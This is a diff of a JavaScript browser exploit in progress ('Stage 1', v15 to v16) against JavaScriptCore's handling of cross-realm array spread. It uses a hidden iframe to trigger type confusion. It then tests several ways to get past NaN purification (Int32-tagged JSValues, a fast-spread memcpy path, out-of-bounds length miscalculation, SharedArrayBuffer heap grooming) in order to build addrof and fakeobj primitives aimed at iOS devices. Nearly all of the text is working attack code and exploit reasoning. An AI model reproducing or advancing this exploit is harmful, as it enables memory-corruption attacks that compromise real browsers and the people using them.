@@ -58,228 +58,46 @@ function i2f(i) { _big[0] = BigInt(i); return _f64[0]; }
 function hex(n) { return '0x' + BigInt(n).toString(16).padStart(16, '0'); }
 
 // ============================================================
-// STAGE 1 — CVE-2026-112659 — v15
+// STAGE 1 — CVE-2026-112659 — v16
 //
-// ANALYSIS DOC REVEALS:
-//   NewArrayWithSpread (case 0x124) uses globalObjectFor(node.CodeOrigin)
-//   Structure at offset 0x3c4 from globalObject → local realm's ArrayWithDouble structure
-//   This is confirmed as the type confusion mechanism
+// v15 RESULTS SUMMARY:
+//   ALL read paths → 0x7ff8... (purifyNaN fires everywhere)
+//   SAB grooming → 0 overlaps (different allocators, dead end)
+//   OOB via rawCopyOOB → bounds checked, nothing leaks
+//   Identity confirmed: confused[i][0] === victim for all i
 //
-// STANDARD JSC EXPLOIT PATTERN (from doc):
-//   addrof: confused_array[0] = obj  (WRITE as JSValue via interpreter)
-//           f64[0]                    (READ those bytes via Float64Array view)
-//   fakeobj: f64[0] = addr_double    (WRITE raw bits via Float64Array)
-//            confused_array[0]        (READ as object via interpreter)
+// CVE DOC KEY INSIGHT (missed in v15):
 //
-//   KEY: confused_array and f64 SHARE the same backing memory!
+// 1. canDoFastSpread FAST PATH — bulk butterfly memcpy
+//    When JSC detects a spread of an ArrayWithDouble, it skips per-element
+//    ToNumber/purifyNaN and does a raw C++ memcpy of the butterfly slots.
+//    This is the "fast path" — no JS boundary, no purifyNaN gate.
+//    Our confused array HAS ArrayWithDouble structure (confirmed via case 0x124).
+//    If canDoFastSpread returns true on our confused array AND JSC takes
+//    the internal C++ bulk copy, the raw 0xFFFF_ptr bits land in the
+//    destination butterfly WITHOUT purification.
+//    The destination can be scanned via BigInt64Array if we overlap it.
 //
-// WHY PURIFY NAN DOESN'T BLOCK THIS:
-//   WRITE path: confused_array[0] = obj
-//     → interpreter sees ArrayWithContiguous (actual storage)
-//     → stores JSValue (0xFFFF_ptr) directly to butterfly[0]
-//     → NO purifyNaN on write of an object to ContiguousStorage
-//   READ path: f64[0] where f64 is a Float64Array over the SAME memory
-//     → Float64Array.[[Get]](0) reads 8 raw bytes from backing buffer
-//     → returns them as a Number (raw IEEE754)
-//     → BUT purifyNaN fires here: Float64Array reads always purify NaN JSValues!
+// 2. getSpreadLengthFromInlineCallFrame WRONG LENGTH → OOB WRITE
+//    Doc: "wrong length → buffer overflow"
+//    If the spread reads MORE elements than the butterfly has due to
+//    inline call frame length miscalculation, it reads past butterfly end
+//    into adjacent GC aux heap. Adjacent heap = adjacent butterflies.
+//    Those adjacent butterflies contain raw JSValues (0xFFFF_ptrs).
+//    The spread writes these into the new array's butterfly.
+//    Then we scan that new array for 0xFFFF_ptr patterns.
 //
-// WAIT — purifyNaN fires on Float64Array reads too (confirmed v13).
-// So the shared-memory approach ALSO hits purifyNaN.
-//
-// THE REAL TRICK (re-reading the doc's addrof):
-//   The confused array IS a Float64Array that THINKS it's ArrayWithDouble
-//   but whose backing has been populated with an object JSValue.
-//   After type confusion, the GET operation on the confused array
-//   goes through the WRONG code path (ArrayWithDouble GetByVal in JIT)
-//   which does loadDouble WITHOUT calling purifyNaN first.
-//
-//   The question is: does JSC's loadDouble path in JIT call purifyNaN?
-//   From our testing: YES it does. 0x7ff8... is the result.
-//   BUT: the standard JSC addrof exploit works. So either:
-//   (a) Some versions of JSC don't purifyNaN on loadDouble
-//   (b) The exploit uses a DIFFERENT read path
-//   (c) The exploit uses Float64Array.set() fast path that skips purifyNaN
-//
-// FROM CVE ANALYSIS DOC — GHIDRA finding for case 0x124:
-//   The abstract value is SET from local realm Structure at 0x3c4.
-//   This means JSC TRACKS the confused array as ArrayWithDouble.
-//   GetByVal on ArrayWithDouble in JIT: compileGetByValOnDoubleSpectulation
-//   → JSC::DFG::SpeculativeJIT::compileGetByValOnDoubleSpeculation
-//   → calls JSValue::JSValue(EncodedJSValue) → purifyNaN is IN that constructor
-//
-//   EXCEPT: in some JIT paths, the data is read via jsDoubleNumber()
-//   which returns: if the bits form a NaN → NaN, else the double.
-//   BUT jsDoubleNumber calls purifyNaN.
-//
-// THE UNEXPLORED PATH:
-//   What if we use Float64Array DIRECTLY as the confused object?
-//   i.e., the "foreign" array IS a Float64Array:
-//     foreign = new iframeRealm.Float64Array([victim_addr_encoded])
-//   Then [...foreign] in the local realm gets confused?
-//   TypedArrays spread differently than regular arrays.
-//
-// APPROACH A: Float64Array.prototype.set() fast path
-//   JSC has a fast path in Float64Array.set() that does a memcpy
-//   when both source and destination are Float64Array.
-//   If we can make the source look like a Float64Array (via type confusion),
-//   JSC might memcpy the raw butterfly bits directly into the destination!
-//
-// APPROACH B: Confused TypedArray — spread a foreign Float64Array
-//   foreign = new iframeRealm.Float64Array(8)
-//   foreign[0] = victim_double_encoding  (some known value)
-//   Then spread this TypedArray into a local array.
-//   The local spread array thinks it has a certain type but actually has TypedArray data.
-//
-// APPROACH C: The WRITE-SIDE exploit
-//   We can WRITE an object's JSValue to butterfly[0] via interpreter.
-//   That JSValue (0xFFFF_ptr) is now IN the butterfly.
-//   We need to read it back WITHOUT purifyNaN.
-//
-//   IDEA: Use the confused array as a SOURCE for another confusion!
-//   Step 1: Create confused_A with victim at slot[0]
-//     → butterfly_A[0] = JSValue(victim) = 0xFFFF_ptr
-//   Step 2: Create confused_B from confused_A
-//     → [...confused_A] with confused_A being ArrayWithDouble (another confusion)
-//     → butterfly_B[0] = raw bytes from butterfly_A[0] = 0xFFFF_ptr
-//     → But confused_B slot[0] is still read as double → purifyNaN → 0x7ff8
-//
-//   IDEA 2: confused_A's slot 1-7 are CLEAN DOUBLES.
-//   We can READ those slots without purifyNaN issues.
-//   butterfly_A[1] = 0x400199999999999a (2.2 raw bits = not a NaN!)
-//   Reading confused_A[1] via JIT → 2.2 (no purifyNaN because it's not NaN)
-//
-//   KEY INSIGHT: If we can get the POINTER VALUE into slots 1-7
-//   (which are clean doubles, not NaN), we can read them back cleanly!
-//
-//   HOW: confused_A[0] = victim (JSValue written to butterfly_A[0])
-//        What if confused_A[1] = JSValue of a FLOAT-encoded POINTER?
-//
-//        JSC heap addresses on iOS: 0x000000XXXXXXXXXX
-//        These are NOT in the NaN range (0x7FF8..., 0xFFFF...)
-//        A raw pointer like 0x000000013F200000 as IEEE754 = subnormal double
-//        When stored in butterfly[1], it's NOT a NaN so loadDouble works!
-//
-//   PLAN:
-//   1. Create foreign array with [1.1, victim_ptr_as_double, 3.3, ...]
-//      where victim_ptr_as_double = i2f(raw_ptr) = a valid non-NaN double
-//      (addresses like 0x00007F... are within normal double range as LE bits)
-//   2. Wait — we don't know victim_ptr_as_double without addrof first.
-//
-//   ALTERNATIVE: Use WASM to encode the address differently.
-//   From v14: WASM reinterpret WORKS (confirmed 0xdeadbeefcafebabe preserved).
-//   The issue is purifyNaN fires when EVALUATING confused[0] as an argument.
-//   Because JSC sees confused[0] as an OBJECT and calls ToNumber.
-//
-//   But what about confused[1]? confused[1] = 2.2 (a double, not an object).
-//   When we do WASM reinterpret(confused[1]):
-//   → JIT reads confused[1] via loadDouble → 2.2 → no purifyNaN needed
-//   → passes to WASM as f64 2.2
-//   → WASM reinterpret → 0x400199999999999a ← CORRECT!
-//
-//   Now: if we can get the victim's JSValue bits into confused[1]...
-//
-// THE MASTER PLAN:
-//
-// Phase 1: Get victim's JSValue into a non-NaN "carrier" double
-//   The victim JSValue is 0xFFFF_000000000000 | ptr
-//   This IS a NaN (top bits 0x7FF8 or higher → NaN range).
-//   We CANNOT directly carry this as a float without purifyNaN firing.
-//
-//   UNLESS: we XOR it with a known key to make it non-NaN.
-//   But we'd need to know it first to XOR it.
-//
-// Phase 2: Side-channel for approximate address
-//   iOS arm64e heap: objects allocated around 0x000000nnnnnnnnnn range
-//   These ARE valid doubles (not NaN).
-//   If we can get the RAW POINTER (without the 0xFFFF prefix) as a double
-//   and read it via JIT, we're close to addrof.
-//
-//   The raw pointer = JSValue & 0x0000FFFFFFFFFFFF
-//   = an integer in range [0, 2^48)
-//   As IEEE754: could be anything, but most JSC heap ptrs are in range
-//   0x000000013F000000 to 0x0000001FFFFFFFFF
-//   These encode as normalized double values (exponent ~0x402 to ~0x41F)
-//   → NOT NaN, NOT denormal → they'd load fine via loadDouble!
-//
-// APPROACH D — THE KEY TEST:
-//   What if we write confused[0] = victim (via interpreter, sets JSValue)
-//   Then access confused[0] via a path that DOES NOT go through the JIT's
-//   purifyNaN gate?
-//
-//   The JIT purifyNaN gate fires for ArrayWithDouble loadDouble.
-//   But what about: confused.at(0) ? Same as [0].
-//   confused.slice(0,1)[0] ? Makes a copy, same issue.
-//
-//   WHAT ABOUT DataView over confused's backing?
-//   We can't get a DataView over the confused array's butterfly directly in JS.
-//
-// APPROACH E — USE THE WASM MEMORY AS A SHARED REGION:
-//   WASM memory is accessible from both WASM and JS.
-//   What if we do:
-//   1. Have WASM memory at known address (we can get it via ArrayBuffer)
-//   2. Use the confused array to WRITE an object's JSValue to WASM memory
-//      (by making the confused array's butterfly overlap with WASM memory)
-//   3. Then read from WASM memory via BigInt64Array (no purifyNaN!)
-//
-//   But this requires the same grooming problem.
-//
-// ============================================================
-// v15 ACTUAL APPROACH: Focus on what we now know works differently
-//
-// FROM V14: JIT rawCopy(confused, _rc_buf, 0) triggers valueOf (calls=1)
-// This means the JIT DEOPTIMIZED when it hit the confused array,
-// then the INTERPRETER ran, saw the object at slot[0],
-// tried to store it to Float64Array → ToNumber → valueOf fired.
-//
-// So _rc_buf[0] after rawCopy = valueOf return (a double we control)
-//
-// FROM CVE ANALYSIS: The confused array's Structure is local ArrayWithDouble.
-// JSC's JIT will speculate ArrayWithDouble for loads from this array.
-// But the actual storage is ArrayWithContiguous.
-//
-// CRITICAL UNEXPLORED PATH:
-//   What if we DON'T warm the JIT for the target array?
-//   Instead, let the DFG (not FTL) handle the read.
-//   DFG generates different code from FTL and may have different purifyNaN behavior.
-//
-//   OR: Use the confused array in a way that hits the SPREAD node AGAIN.
-//   [...confused] where confused already has the wrong structure.
-//   The result of this second spread may expose the raw bits differently.
-//
-// LET'S TEST THE MOST PROMISING PATHS:
-//
-// TEST 1: Float64Array.prototype.set(confused) fast path
-//   If JSC detects source is "ArrayWithDouble" (the confused structure),
-//   it may use a fast memcpy path that skips per-element ToNumber/purifyNaN.
-//
-// TEST 2: Double-spread: [...[...confused]]
-//   Spread a confused array again to see if the second level leaks bits.
-//
-// TEST 3: confused array as a source for Array.from with a mapFn
-//   Array.from(confused, x => x) — does mapFn receive the raw value differently?
-//
-// TEST 4: The WRITE direction
-//   Write object to confused[0] via interpreter.
-//   Then read confused[0] via specific paths that might bypass purifyNaN:
-//     - Reflect.get(confused, 0)
-//     - Object.assign({}, confused)[0] (makes a copy via different path)
-//     - JSON.stringify then parse confused
-//     - for...of loop
-//     - destrucuring: const [a] = confused
-//
-// TEST 5: Use confused array slot[0] = ArrayBuffer, then read back
-//   If slot[0] is an ArrayBuffer, confused[0] via interpreter = the ArrayBuffer.
-//   But via JIT (ArrayWithDouble path), it reads the JSValue of the ArrayBuffer.
-//   The JSValue of an ArrayBuffer IS a pointer (0xFFFF_ptr).
-//   This is the same as any other object — still purified on float read.
-//   BUT: ArrayBuffer has a known structure that we can use.
-//   If we set confused[0] = ab (ArrayBuffer), then craft a fake ArrayBuffer
-//   using the JSValue address leak...
-//
-// TEST 6: SPRAY AND READ - look for butterfly adjacency
-//   Allocate many confused arrays rapidly.
-//   Try OOB read via length confusion.
-//   The confused array's length = 8. But if we can make JIT believe length > 8...
+// 3. Int32-tagged JSValue in slot[0] — non-NaN bypass
+//    JSC Int32 encoding: JSValue = 0x00000000_IIIIIIII
+//    This is NOT a NaN (exponent bits are 0).
+//    If slot[0] holds an Int32 JSValue instead of a cell pointer,
+//    loadDouble returns the raw bits WITHOUT calling purifyNaN
+//    (purifyNaN only fires when isNaN(bits) == true).
+//    How: iframe stores a small integer at slot[0] of the foreign array.
+//    JSC stores it as Int32-tagged JSValue in ContiguousStorage.
+//    After confusion, confused[0] via JIT reads raw bits = Int32 JSValue.
+//    Result: we can read the low 32 bits of any JSValue we put there.
+//    Use this to build a relative address oracle.
 //
 // ============================================================
 
@@ -289,12 +107,19 @@ async function init() {
   await new Promise(resolve => {
     const f = document.createElement('iframe');
     f.style.cssText = 'display:none';
+    // Key: iframe creates arrays where slot[0] can be int, object, or double
     f.srcdoc = `<html><script>
-      window._mkdbl  = () => [1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8];
-      window._mkmix  = (obj) => { const a=[1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8]; a[0]=obj; return a; };
-      window._mkall  = (...o) => [...o];
-      window._mk16   = (obj) => { const a=[1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8,9.9,10.1,11.1,12.1,13.1,14.1,15.1,16.1]; a[0]=obj; return a; };
-      window._ready  = true;
+      window._mkdbl   = () => [1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8];
+      window._mkmix   = (obj) => { const a=[1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8]; a[0]=obj; return a; };
+      window._mkint   = (n)   => { const a=[1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8]; a[0]=n; return a; };
+      window._mkall   = (...o) => [...o];
+      window._mk16    = (obj) => { const a=[1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8,9.9,10.1,11.1,12.1,13.1,14.1,15.1,16.1]; a[0]=obj; return a; };
+      window._mkinline = (obj, n) => {
+        // Creates array via inlined spread — triggers inline call frame tracking
+        function inner() { return [obj, 1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7]; }
+        return inner();
+      };
+      window._ready   = true;
     <\/script></html>`;
     f.onload = () => { iframeRealm = f.contentWindow; resolve(); };
     document.body.appendChild(f);
@@ -320,482 +145,501 @@ async function jit_warmup() {
 }
 
 // ============================================================
-// TEST 1: Float64Array.prototype.set(confused) fast path
-// JSC may use a typed memcpy fast path when it thinks source is F64 array
-// ============================================================
-async function test1_f64_set_fastpath() {
-  L.info('=== TEST 1: Float64Array.set(confused) fast path ===');
-
-  const victim = { _t1_: 0xBEEF };
-  const foreign = iframeRealm._mkmix(victim);
-  const confused = do_spread_arr(foreign);
-
-  // Create destination Float64Array
-  const dst_buf = new ArrayBuffer(64);
-  const dst_f64 = new Float64Array(dst_buf);
-  const dst_big = new BigUint64Array(dst_buf);
-
-  // Set via Float64Array.prototype.set
-  // JSC checks if source is an array-like. If source has ArrayWithDouble structure
-  // (which the confused array does), it may take a fast typed array copy path
-  dst_f64.set(confused);
-
-  L.info('Float64Array.set(confused) results:');
-  for (let i = 0; i < 8; i++) {
-    const bits = dst_big[i];
-    const t16 = bits >> 48n;
-    const mark = t16 === 0xffffn ? ' ← JSValue PTR! ADDROF!' :
-                 bits === 0x7ff8000000000000n ? ' (purified NaN)' : '';
-    L.info(`  slot[${i}]: ${hex(bits)}${mark}`);
-  }
-
-  // Also try: Array.prototype.copyWithin (internal copy, same backing)
-  const confused2 = do_spread_arr(iframeRealm._mkmix(victim));
-  const dst2_buf = new ArrayBuffer(64);
-  const dst2_f64 = new Float64Array(dst2_buf);
-  const dst2_big = new BigUint64Array(dst2_buf);
-  // Set each element manually
-  for (let i = 0; i < 8; i++) {
-    dst2_f64[i] = confused2[i];
-  }
-  L.info('Manual element-by-element copy to Float64Array:');
-  for (let i = 0; i < 8; i++) {
-    const bits = dst2_big[i];
-    if ((bits >> 48n) === 0xffffn) {
-      L.crit(`  slot[${i}]: ${hex(bits)} ← JSValue PTR! ADDROF!`);
-    } else if (bits !== 0x7ff8000000000000n) {
-      L.info(`  slot[${i}]: ${hex(bits)}`);
-    }
-  }
-  const bits0 = dst2_big[0];
-  L.info(`  slot[0]: ${hex(bits0)} (${bits0 === 0x7ff8000000000000n ? 'purified' : 'raw bits!'})`);
-}
-
-// ============================================================
-// TEST 2: Double-spread — spread the confused array again
-// [...[...confused]] — does the outer spread expose raw bits?
-// ============================================================
-async function test2_double_spread() {
-  L.info('=== TEST 2: Double-spread [...[...confused]] ===');
-
-  const victim = { _t2_: 0xCAFE };
-  const foreign = iframeRealm._mkmix(victim);
-  const confused = do_spread_arr(foreign);
-
-  // Single spread = confused (what we have)
-  // Double spread: take confused (which JIT thinks is ArrayWithDouble)
-  // and spread it again — the SECOND spread node operates on confused
-  // which has ArrayWithDouble structure → may produce a different confused array
-  const double_spread = [...confused];
-
-  L.info(`confused[0] type: ${typeof confused[0]}`);
-  L.info(`double_spread[0] type: ${typeof double_spread[0]}`);
-  rawCopy(confused, _rc_buf, 0);
-  const bits_1 = f2i(_rc_buf[0]);
-  rawCopy(double_spread, _rc_buf, 0);
-  const bits_2 = f2i(_rc_buf[0]);
-  L.info(`confused[0] JIT bits:      ${hex(bits_1)}`);
-  L.info(`double_spread[0] JIT bits: ${hex(bits_2)}`);
-  if ((bits_2 >> 48n) === 0xffffn) {
-    L.crit(`double_spread[0] = JSValue PTR! ${hex(bits_2)}`);
-  }
-
-  // Also try: spread into another function that doesn't have double warmup
-  function fresh_spread(x) { return [...x]; }
-  const fresh = fresh_spread(confused);
-  rawCopy(fresh, _rc_buf, 0);
-  const bits_f = f2i(_rc_buf[0]);
-  L.info(`fresh_spread(confused)[0] JIT bits: ${hex(bits_f)}`);
-  if ((bits_f >> 48n) === 0xffffn) {
-    L.crit(`fresh_spread = JSValue PTR! ${hex(bits_f)}`);
-  }
-}
-
-// ============================================================
-// TEST 3: Various read paths — looking for one that skips purifyNaN
-// ============================================================
-async function test3_read_paths() {
-  L.info('=== TEST 3: Alternative read paths ===');
-
-  const victim = { _t3_: 0xDEAD };
-  const foreign = iframeRealm._mkmix(victim);
-  const confused = do_spread_arr(foreign);
-
-  // Path A: Reflect.get
-  const reflect_val = Reflect.get(confused, 0);
-  L.info(`Reflect.get(confused, 0): type=${typeof reflect_val}`);
-  rawCopy([reflect_val], _rc_buf, 0);
-  L.info(`  JIT bits of reflect val: ${hex(f2i(_rc_buf[0]))}`);
-
-  // Path B: Object.assign({}, confused)[0]
-  const assigned = Object.assign({}, confused);
-  L.info(`Object.assign({},confused)[0]: type=${typeof assigned[0]}`);
-  if (typeof assigned[0] === 'number') {
-    L.info(`  value: ${hex(f2i(assigned[0]))}`);
-  }
-
-  // Path C: Destructuring
-  const [dest0, dest1] = confused;
-  L.info(`destructure [a]=confused: a type=${typeof dest0}`);
-  if (typeof dest0 === 'number') {
-    L.info(`  bits: ${hex(f2i(dest0))}`);
-  }
-
-  // Path D: for...of
-  let forof_val = null;
-  for (const v of confused) { forof_val = v; break; }
-  L.info(`for...of confused: type=${typeof forof_val}`);
-
-  // Path E: Array.from with map
-  const mapped = Array.from(confused, x => x);
-  L.info(`Array.from(confused, x=>x)[0]: type=${typeof mapped[0]}`);
-  if (typeof mapped[0] === 'number') {
-    L.info(`  bits: ${hex(f2i(mapped[0]))}`);
-  }
-
-  // Path F: spread into Map
-  const m = new Map([[0, confused[0]]]);
-  L.info(`Map[[0,confused[0]]].get(0): type=${typeof m.get(0)}`);
-
-  // Path G: Atomics store/load on a SAB using confused[0] as the value
-  // Atomics.store coerces to integer — ToInt32(confused[0]) = 0 (from v13)
-  // But BigInt atomic: confused[0] must be BigInt — will throw
-  const sab = new SharedArrayBuffer(16);
-  const sa32 = new Int32Array(sab);
-  const sa_big = new BigInt64Array(sab);
-  Atomics.store(sa32, 0, confused[0] | 0);
-  const atom_val = Atomics.load(sa32, 0);
-  L.info(`Atomics.store(sa32, 0, confused[0]|0) → load = ${atom_val}`);
-
-  // Path H: Use confused[0] as a DataView method arg
-  const dv = new DataView(new ArrayBuffer(8));
-  try {
-    dv.setFloat64(0, confused[0], true);
-    const dv_big = new BigUint64Array(dv.buffer);
-    L.info(`DataView.setFloat64(confused[0]) → ${hex(dv_big[0])}`);
-  } catch(e) {
-    L.info(`DataView.setFloat64(confused[0]) threw: ${e.message}`);
-  }
-
-  // Path I: confused[0] in a typed array constructor
-  const f64_from_confused = new Float64Array([confused[0]]);
-  const f64_from_big = new BigUint64Array(f64_from_confused.buffer);
-  L.info(`new Float64Array([confused[0]])[0] bits: ${hex(f64_from_big[0])}`);
-}
-
-// ============================================================
-// TEST 4: Write direction — write object to confused, check butterfly
-// From the doc's addrof pattern:
-//   confused_array[0] = obj  → writes JSValue to butterfly
-//   f64_view[0]              → reads raw bytes from same memory
+// TEST 1: Int32-tagged JSValue bypass
 //
-// We need confused_array and f64_view to SHARE the same backing.
-// In standard JSC exploit: confused array IS a Float64Array via JSCell confusion.
-// Our confused array is a regular Array — butterfly is in GC aux heap.
+// JSC NaN-boxing:
+//   Cell pointer: 0xFFFF_000000000000 | ptr  → isNaN → purified
+//   Double:       raw IEEE754                → not NaN → passes
+//   Int32:        0x00000000_IIIIIIII        → NOT NaN (exp bits = 0) → PASSES!
 //
-// BUT: what if we use the confused array's butterfly as an ArrayBuffer?
-// We can't do this directly in JS...
+// If we put a small integer at slot[0] of the foreign array,
+// JSC stores it as an Int32-tagged JSValue in ContiguousStorage.
+// After confusion, JIT reads slot[0] as a double → raw bits = Int32 JSValue.
+// Since 0x00000000_IIIIIIII is not a NaN, purifyNaN does NOT fire.
+// We get back the raw JSValue bits!
 //
-// ALTERNATIVE: Use SAB as the bridge
-//   1. Create SAB (mmap'd memory)
-//   2. Create confused array where the butterfly happens to overlap with SAB
-//   3. Write object to confused[0] (stores JSValue to butterfly = SAB)
-//   4. Read via BigInt64Array(sab) → raw bits
-//
-// DIFFERENT ANGLE: use ArrayBuffer in-place of butterfly
-//   Actually JSC TypedArrays: Float64Array(8) has an ArrayBuffer backing.
-//   If we create a confused TYPED ARRAY (not regular Array), the backing is
-//   accessible via .buffer property!
-//
-//   Can we create a confused TypedArray?
-//   iframeRealm's Float64Array:
-//     foreign_typed = new iframeRealm.Float64Array(8)
-//     foreign_typed[0] = 1.1; ... (all doubles)
-//     Warm [...foreign_typed] in do_spread_arr
-//     Then foreign_typed[0] = victim_obj
-//     confused_typed = do_spread_arr(foreign_typed)
-//
-//   The result confused_typed is a regular Array (spread always gives Array).
-//   But during the spread, if JSC uses a typed array fast path...
+// This gives us a channel to READ Int32 JSValues from the butterfly.
+// Not addrof yet, but confirms the channel is open.
 // ============================================================
-async function test4_typed_array_as_foreign() {
-  L.info('=== TEST 4: Typed array as foreign source ===');
+async function test1_int32_bypass() {
+  L.info('=== TEST 1: Int32 JSValue non-NaN bypass ===');
+  L.info('Int32 JSValues are 0x00000000_IIIIIIII — NOT NaN — purifyNaN skips them');
 
-  // Create a Float64Array in the iframe realm
-  // Warmup: spread a foreign Float64Array into do_spread_arr
-  const foreign_dbl_typed = new iframeRealm.Float64Array(8);
-  for (let i = 0; i < 8; i++) foreign_dbl_typed[i] = (i+1) * 1.1;
+  // Test multiple integer values
+  const test_ints = [0, 1, 2, 42, 0x1234, 0x7fffffff, -1, -42];
 
-  // Warm up do_spread_arr with this typed array
-  function spread_typed(x) { return [...x]; }
-  for (let i = 0; i < 100000; i++) spread_typed(foreign_dbl_typed);
-  L.ok('spread_typed warmed with foreign Float64Array');
-
-  // Now: replace element 0 with an object
-  const victim = { _t4_: 0xFACE };
-  foreign_dbl_typed[0] = victim;  // TypedArray[0] = object → ToNumber → stored as NaN!
-  // Wait: TypedArray[0] = object calls ToNumber(object) first → NaN → stores NaN
-  // The object is NOT stored as JSValue in a TypedArray backing
-  // TypedArrays always call ToNumber before storing
-  L.info(`foreign_dbl_typed[0] after setting victim: ${foreign_dbl_typed[0]}`);  // NaN
-
-  // So TypedArray approach doesn't work for storing a JSValue directly.
-  // BUT: what if the foreign object is a regular Array that LOOKS LIKE a typed array
-  // to JSC's spread code?
-
-  // Try: use the confused array itself as source for another typed array operation
-  const victim2 = { _t4b_: 0xBEEF };
-  const foreign2 = iframeRealm._mkmix(victim2);
-  const confused = do_spread_arr(foreign2);  // confused has ArrayWithDouble structure
-
-  // Now use confused as source for Float64Array constructor
-  // JSC sees confused as ArrayWithDouble → may use fast typed copy path
-  const f64_from = new Float64Array(confused);
-  const big_from = new BigUint64Array(f64_from.buffer);
-  L.info('new Float64Array(confused) results:');
-  for (let i = 0; i < 8; i++) {
-    const bits = big_from[i];
-    if ((bits >> 48n) === 0xffffn) {
-      L.crit(`  slot[${i}]: ${hex(bits)} ← ADDROF via Float64Array constructor!`);
-    } else if (bits !== 0x7ff8000000000000n || i === 0) {
-      L.info(`  slot[${i}]: ${hex(bits)}`);
-    }
-  }
-
-  // Also: Int32Array(confused) — ToInt32 on each element
-  // For confused[0] (object): ToInt32 calls valueOf → we get valueOf return |0
-  // For confused[1-7] (doubles): normal conversion
-  const i32_from = new Int32Array(confused);
-  L.info(`Int32Array(confused)[0] = ${i32_from[0]} = 0x${(i32_from[0]>>>0).toString(16)}`);
-  L.info(`Int32Array(confused)[1] = ${i32_from[1]} = 0x${(i32_from[1]>>>0).toString(16)}`);
-}
-
-// ============================================================
-// TEST 5: THE REAL ADDROF ATTEMPT — write then read via SAB overlap
-// More aggressive grooming: try different SAB sizes, timing, GC pressure
-// ============================================================
-async function test5_aggressive_sab() {
-  L.info('=== TEST 5: Aggressive SAB grooming for butterfly overlap ===');
-
-  if (typeof SharedArrayBuffer === 'undefined') { L.warn('No SAB'); return; }
-
-  const victim = { _t5_: 0xAAAA };
-
-  // Strategy: allocate SABs of EXACT butterfly size for 8-element array
-  // A butterfly for 8 ArrayWithDouble elements:
-  //   Header: publicLength(4) + vectorLength(4) = 8 bytes at butterfly[-1]
-  //   Data: 8 × 8 = 64 bytes at butterfly[0..7]
-  //   Total from base of allocation: 72 bytes? Or just 64?
-  // JSC butterflies are allocated from auxiliarySpace.
-  // The butterfly pointer points to butterfly[0], not the header.
-  // So we need a SAB whose data starts at butterfly[0].
-
-  // Try multiple SAB sizes: 64, 72, 80, 128
-  const SAB_SIZES = [64, 72, 80, 128, 256];
-
-  for (const SAB_SIZE of SAB_SIZES) {
-    const N = 4096;
-    const sabs = [];
-    const bigints = [];
-
-    for (let i = 0; i < N; i++) {
-      const s = new SharedArrayBuffer(SAB_SIZE);
-      const b = new BigInt64Array(s);
-      Atomics.store(b, 0, BigInt(i + 1));  // fingerprint (non-zero)
-      sabs.push(s);
-      bigints.push(b);
-    }
-
-    // Free alternating
-    for (let i = 0; i < N; i += 2) {
-      sabs[i] = null;
-      bigints[i] = null;
-    }
-
-    // GC pressure
-    for (let g = 0; g < 5; g++) new Array(50000).fill(0);
-
-    // Create confused array
-    const foreign = iframeRealm._mkmix(victim);
+  for (const n of test_ints) {
+    // iframe stores integer n at slot[0] of foreign array
+    // JSC in iframe realm stores it as ContiguousStorage[0] = Int32(n)
+    const foreign = iframeRealm._mkint(n);
     const confused = do_spread_arr(foreign);
 
-    // Scan survivors for modified slots
-    let found = 0;
-    for (let i = 1; i < N; i += 2) {
-      if (!bigints[i]) continue;
-      const v0 = BigInt.asUintN(64, Atomics.load(bigints[i], 0));
-      const expected = BigInt(i + 1);
-      if (v0 !== expected) {
-        const t16 = v0 >> 48n;
-        if (t16 === 0xffffn) {
-          L.crit(`SAB[${i}][0] size=${SAB_SIZE}: ${hex(v0)} ← JSValue PTR! ADDROF!`);
-          L.crit(`  victim addr = ${hex(v0 & 0xffffffffffffn)}`);
-          found++;
-        } else {
-          L.warn(`SAB[${i}][0] size=${SAB_SIZE}: modified ${hex(v0)} (was ${expected})`);
-        }
-      }
+    // Read slot[0] via JIT (rawCopy)
+    rawCopy(confused, _rc_buf, 0);
+    const bits = f2i(_rc_buf[0]);
+
+    // Also read directly
+    const direct = confused[0];
+
+    if (bits === 0x7ff8000000000000n) {
+      L.warn(`int ${n}: JIT bits=0x7ff8... (purified — still NaN?)`);
+    } else if (bits === 0n) {
+      L.info(`int ${n}: JIT bits=0x0000000000000000 (zero — Int32(0) confirmed?)`);
+    } else {
+      L.crit(`int ${n}: JIT bits=${hex(bits)} ← RAW INT32 JSVALUE! direct type=${typeof direct}`);
     }
 
-    if (found === 0) {
-      L.info(`SAB size=${SAB_SIZE}: no overlap (checked ${N/2} survivors)`);
+    // Check: is the raw bits = 0x00000000_IIIIIIII pattern?
+    const expected_int32_jsval = BigInt(n >>> 0);  // low 32 bits unsigned
+    if (bits === expected_int32_jsval) {
+      L.crit(`  CONFIRMED: bits match Int32 JSValue pattern 0x00000000_${(n>>>0).toString(16).padStart(8,'0')}`);
+    } else if (bits === BigInt(n | 0) + (BigInt(n < 0 ? 0xffffffff00000000n : 0n))) {
+      L.info(`  Signed match: ${hex(bits)}`);
     }
+  }
 
-    // Cleanup
-    sabs.length = 0;
-    bigints.length = 0;
+  // Key test: if int32 bypass works, we have a channel.
+  // Now: put an OBJECT at slot[0], also put known int at slot[1]
+  // After confusion:
+  //   slot[0] JIT → 0xFFFF_ptr (purified to 0x7ff8) ← still blocked
+  //   slot[1] JIT → 2.2 (double, not NaN) ← works fine
+  // But what if we put object at slot[1] with int at slot[0]?
+  // We can't do that via _mkmix (it sets obj at slot[0])
+  // Let's make a foreign array where slot[1] = object, rest = doubles
+  // Then confused[1] via JIT → 0xFFFF_ptr (purified) ← still blocked
+  //
+  // The int32 insight: we CAN read Int32 JSValues from the butterfly.
+  // Question: can we get the POINTER BITS as an Int32?
+  // Pointers are 48-bit. Int32 is 32-bit. Can't fit a full ptr in Int32.
+  // BUT: low 32 bits of a pointer via confused[0] |0 → 0 (from v13/v15)
+  // That's because JIT path returns NaN, and NaN|0 = 0.
+  // If we could get the raw ptr bits past purifyNaN, we'd have it.
+  L.info('Int32 bypass channel test complete');
+}
+
+// ============================================================
+// TEST 2: canDoFastSpread fast path — bulk butterfly memcpy
+//
+// canDoFastSpread @ 0x199939040 decides if JSC can skip the iterator
